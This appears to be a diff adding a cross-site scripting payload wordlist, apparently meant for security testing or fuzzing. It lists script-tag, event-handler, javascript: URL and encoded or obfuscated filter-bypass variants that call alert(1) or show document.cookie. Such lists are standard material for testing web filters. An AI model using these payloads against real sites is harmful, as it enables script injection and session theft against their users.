@@ -1,0 +1,99 @@
+<script>alert(1)</script>
+<script>alert('XSS')</script>
+<img src=x onerror=alert(1)>
+<img src=x onerror=alert('XSS')>
+<svg onload=alert(1)>
+<svg/onload=alert(1)>
+<body onload=alert(1)>
+<iframe src=javascript:alert(1)>
+<a href=javascript:alert(1)>click</a>
+"><script>alert(1)</script>
+'><script>alert(1)</script>
+"><img src=x onerror=alert(1)>
+'><img src=x onerror=alert(1)>
+<ScRiPt>alert(1)</sCrIpT>
+<SCRIPT>alert(1)</SCRIPT>
+<script>alert(document.cookie)</script>
+<script>alert(document.domain)</script>
+<details open ontoggle=alert(1)>
+<input autofocus onfocus=alert(1)>
+<select autofocus onfocus=alert(1)>
+<textarea autofocus onfocus=alert(1)>
+<video src=1 onerror=alert(1)>
+<audio src=1 onerror=alert(1)>
+<source src=1 onerror=alert(1)>
+<object data=javascript:alert(1)>
+<embed src=javascript:alert(1)>
+%3Cscript%3Ealert(1)%3C%2Fscript%3E
+%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E
+<script>alert(1)</script>
+<svg><script>alert(1)</script></svg>
+<svg><a><animate attributeName=href values=javascript:alert(1) /><text>click</text></a></svg>
+<form action=javascript:alert(1)><input type=submit>
+<button formaction=javascript:alert(1)>click</button>
+"><svg/onload=alert&#40;1&#41;>
+'"><svg/onload=confirm(1)>
+{{constructor.constructor('alert(1)')()}}
+<x oncut=alert(1)>text</x>
+<x oncopy=alert(1)>text</x>
+<x onpaste=alert(1)>text</x>
+<div style="x:expression(alert(1))">
+<style>*{background:url("javascript:alert(1)")}</style>
+<link rel=import href=data:text/html,<script>alert(1)</script>>
+<base href=javascript:alert(1)//>
+<meta http-equiv=refresh content=0;url=javascript:alert(1)>
+<script src=data:text/javascript,alert(1)></script>
+javascript:alert(1)
+jaVaScRiPt:alert(1)
+&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;alert(1)
+java&#x0A;script:alert(1)
+java&#x09;script:alert(1)
+java&#x0D;script:alert(1)
+<script>&#97;&#108;&#101;&#114;&#116;(1)</script>
+<script>alert(1)</script>
+<script>eval(String.fromCharCode(97,108,101,114,116,40,49,41))</script>
+<img src=`x` onerror=alert(1)>
+<img """><script>alert(1)</script>">
+<img src=# onerror=alert(1) onmouseover=alert(2)>
+<IMG SRC=JaVaScRiPt:alert(1)>
+<IMG SRC= onmouseover="alert(1)">
+<IMG DYNSRC="javascript:alert(1)">
+<IMG LOWSRC="javascript:alert(1)">
+<BACKGROUND="javascript:alert(1)">
+<BGSOUND SRC="javascript:alert(1)">
+<BR SIZE="&{alert(1)}">
+<LAYER SRC="javascript:alert(1)"></LAYER>
+<LINK REL="stylesheet" HREF="javascript:alert(1)">
+<STYLE>li {list-style-image: url("javascript:alert(1)");}</STYLE>
+<XSS STYLE="xss:expression(alert(1))">
+<XSS STYLE="behavior: url(xss.htc);">
+<TABLE BACKGROUND="javascript:alert(1)">
+<DIV STYLE="background-image: url(javascript:alert(1))">
+<DIV STYLE="background-image:\0075\0072\006C\0028'\006a\0061\0076\0061\0073\0063\0072\0069\0070\0074\003a\0061\006c\0065\0072\0074\0028.1027\0058.1053.1053\0027\0029'\0029">
+<s&#99;ript>alert(1)</script>
+<scrip&#116;>alert(1)</script>
+<scr\0ipt>alert(1)</script>
+<scri\x00pt>alert(1)</script>
+<script/x>alert(1)</script>
+<script >alert(1)</script>
+<script	>alert(1)</script>
+<script
+>alert(1)</script>
+<!--><script>alert(1)</script>
+--><script>alert(1)</script>
+<![CDATA[<script>alert(1)</script>]]>
+<svg><![CDATA[<image xlink:href="]]><img/src=xx:x onerror=alert(1)//"></svg>
+<iframe srcdoc='<script>alert(1)</script>'>
+<iframe src=data:text/html,<script>alert(1)</script>>
+<noscript><p title="</noscript><img src=x onerror=alert(1)>">
+<marquee onstart=alert(1)>
+<isindex type=image src=1 onerror=alert(1)>
+<script>window['ale'+'rt'](1)</script>
+<script>(alert)(1)</script>
+<script>a=alert;a(1)</script>
+<script>top['al'+'ert'](1)</script>
+<script>[].constructor.constructor('alert(1)')()</script>
+<script>Function('alert(1)')()</script>
+<script>new Function('alert(1)')()</script>
+<script>setTimeout('alert(1)')</script>
+<script>setInterval('alert(1)',9999)</script>
